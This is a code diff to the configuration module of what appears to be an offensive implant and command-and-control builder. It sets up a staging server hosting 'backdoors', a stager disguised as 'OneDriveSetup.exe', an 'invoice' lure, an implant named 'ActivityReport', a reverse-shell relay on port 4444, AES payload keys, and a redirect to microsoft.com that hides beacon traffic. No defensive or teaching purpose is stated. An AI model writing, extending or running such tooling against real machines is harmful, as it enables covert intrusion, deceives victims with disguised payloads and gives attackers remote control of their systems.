@@ -21,7 +21,7 @@ DEFAULT_CONFIG = {
     # Station — all URLs derive from this base
     "station":         "http://127.0.0.1",
     "url":             "http://127.0.0.1",
-    "loader_url":      "http://127.0.0.1/backdoors/implant/beacon.bin",
+    # stager_url is derived: station + "/backdoors/stagers/" + stager_filename
     "stager_url":      "http://127.0.0.1/backdoors/stagers/OneDriveSetup.exe",
     # C2 server — what the station calls back to (ThornC2). Separate from station URL.
     "c2_url":          "http://127.0.0.1",
@@ -29,6 +29,9 @@ DEFAULT_CONFIG = {
     "relay_port":      4444,
     # Cover redirect — non-beacon traffic gets 301'd here
     "cover_redirect":  "https://www.microsoft.com",
+    # Payload filenames
+    "stager_filename": "OneDriveSetup.exe",
+    "implant_filename": "ActivityReport",
     # Stager
     "stager_name":     "invoice",
     "stager_output":   "backdoors/stagers",
@@ -104,8 +107,9 @@ def show_config(cfg: dict):
         ("C2 URL",       cfg.get("c2_url", cfg["url"]), "station calls back here (ThornC2)"),
         ("Relay Port",   str(cfg.get("relay_port", 4444)), "TCP relay for reverse shells"),
         ("Cover Redirect", cfg.get("cover_redirect", "https://www.microsoft.com"), "non-beacon traffic redirect"),
-        ("Loader URL",   cfg["loader_url"],              "shellcode the loader fetches"),
-        ("Stager URL",   cfg["stager_url"],              "loader hosted on station"),
+        ("Stager File",  cfg.get("stager_filename", "OneDriveSetup.exe"), "filename served from station"),
+        ("Stager URL",   cfg.get("stager_url", ""),      "derived: station/backdoors/stagers/<filename>"),
+        ("Implant File", cfg.get("implant_filename", "ActivityReport"), "implant output filename"),
     ]
     for name, val, note in fields:
         note_str = f"  {grey(note)}" if note else ""
@@ -117,14 +121,8 @@ def edit_config(cfg: dict) -> dict:
 
     cur_station = _station_base(cfg)
     new_station = prompt("Station base URL        ", cur_station, validate_url)
-    if new_station != cur_station:
-        cfg["station"]    = new_station
-        cfg["url"]        = new_station
-        cfg["loader_url"] = new_station + "/backdoors/implant/beacon.bin"
-        cfg["stager_url"] = new_station + "/backdoors/stagers/OneDriveSetup.exe"
-        info(f"URLs updated to station: {new_station}")
-    else:
-        cfg["station"] = new_station
+    cfg["station"] = new_station
+    cfg["url"]     = new_station
 
     cfg["key"]    = prompt("AES Key    (max 32 bytes)", cfg["key"],    validate_key)
     cfg["iv"]     = prompt("AES IV     (max 16 bytes)", cfg["iv"],     validate_iv)
@@ -136,8 +134,11 @@ def edit_config(cfg: dict) -> dict:
     relay_str = prompt("Relay port   (TCP shells) ", str(cfg.get("relay_port", 4444)), lambda v: True if v.isdigit() else "Port must be a number")
     cfg["relay_port"] = int(relay_str)
     cfg["cover_redirect"] = prompt("Cover redirect URL      ", cfg.get("cover_redirect", "https://www.microsoft.com"), validate_url)
-    cfg["loader_url"] = prompt("Loader shellcode URL    ", cfg["loader_url"],               validate_url)
-    cfg["stager_url"] = prompt("Stager download URL     ", cfg["stager_url"],               validate_url)
+
+    print(grey("\n  Payload filenames:"))
+    cfg["stager_filename"]  = prompt("Stager filename         ", cfg.get("stager_filename",  "OneDriveSetup.exe"))
+    cfg["implant_filename"] = prompt("Implant filename        ", cfg.get("implant_filename", "ActivityReport"))
+    cfg["stager_url"] = cfg["station"].rstrip("/") + "/backdoors/stagers/" + cfg["stager_filename"]
 
     save_config(cfg)
     ok("Configuration saved to build_config.json")
